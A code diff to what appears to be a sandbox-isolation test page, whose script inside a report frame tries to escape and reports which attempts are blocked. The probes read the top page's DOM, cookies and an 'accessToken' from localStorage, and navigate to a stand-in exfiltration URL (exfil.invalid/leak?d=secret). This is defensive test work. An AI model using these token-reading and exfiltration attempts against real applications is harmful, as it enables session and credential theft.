@@ -9,7 +9,7 @@
     <script>
       // Runs inside the report frame and tries every way out of the sandbox it knows. Each attack
       // resolves { blocked, detail }; blocked: true is the desired outcome. Results are posted to the
-      // harness as { __sandboxTest: 'attack-results', results }. Ported from the spec/045 S1 spike.
+      // harness (top) as { __sandboxTest: 'attack-results', results }. Ported from the spec/045 S1 spike.
       // Network targets use exfil.invalid: the test intercepts every request, so nothing leaves CI.
       const EXT = 'https://exfil.invalid/leak?d=secret';
       const violations = [];
@@ -34,10 +34,11 @@
       const attacks = {
         // Isolation from the app page
         'origin is opaque': async () => ({ blocked: self.origin === 'null', detail: 'origin=' + self.origin }),
-        'parent.document': async () => threw(() => parent.document.body.innerHTML.length),
-        'parent.location.href (read)': async () => threw(() => parent.location.href),
-        'parent.localStorage (app token)': async () => threw(() => parent.localStorage.getItem('accessToken')),
-        'parent global': async () => threw(() => parent.__secret),
+        'top.document': async () => threw(() => top.document.body.innerHTML.length),
+        'top.location.href (read)': async () => threw(() => top.location.href),
+        'top.localStorage (app token)': async () => threw(() => top.localStorage.getItem('accessToken')),
+        'top global': async () => threw(() => top.__secret),
+        'parent.document (frame page)': async () => threw(() => parent.document.body.innerHTML.length),
         'top.document.cookie': async () => threw(() => top.document.cookie),
         'top.location = external': async () => threw(() => (top.location = EXT)),
         'window.open': async () => {
@@ -206,7 +207,7 @@
           li.textContent = `${result.blocked ? 'BLOCKED' : 'NOT BLOCKED'} — ${name}: ${result.detail}`;
           document.getElementById('out').append(li);
         }
-        parent.postMessage({ __sandboxTest: 'attack-results', results }, '*');
+        top.postMessage({ __sandboxTest: 'attack-results', results }, '*');
       })();
     </script>
   </body>
